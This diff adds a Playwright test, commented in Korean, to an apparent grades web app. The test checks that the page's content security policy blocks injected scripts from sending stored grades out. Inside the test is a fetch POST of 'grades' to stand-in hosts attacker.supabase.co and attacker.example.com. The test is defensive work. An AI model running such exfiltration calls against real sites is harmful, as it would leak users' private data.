@@ -33,3 +33,15 @@ for (const path of SCREENS) {
     expect(blocked, blocked.join('\n')).toEqual([]);
   });
 }
+
+// 화면에 스크립트가 끼어들어도 브라우저에 저장된 성적을 바깥으로 보내지 못해야 한다. 응답은 시험이 흉내 내므로 실제로 나가지 않는다.
+// *.supabase.co는 누구나 프로젝트를 만들 수 있어 따로 본다. 주소창을 옮기는 방식(location)은 CSP로 막지 못한다(docs/security-report.md 알려진 한계).
+test('화면 안의 스크립트가 바깥 주소로 전송하지 못한다', async ({ page }) => {
+  await page.route(/attacker\.(supabase\.co|example\.com)/, (route) => route.fulfill({ status: 200, headers: { 'access-control-allow-origin': '*' }, body: 'ok' }));
+  await page.goto('/#kim');
+  await ready(page);
+  for (const url of ['https://attacker.supabase.co/rest/v1/x', 'https://attacker.example.com/x']) {
+    const result = await page.evaluate((u) => fetch(u, { method: 'POST', body: 'grades' }).then(() => '보내짐', () => '막힘'), url);
+    expect(result, url).toBe('막힘');
+  }
+});
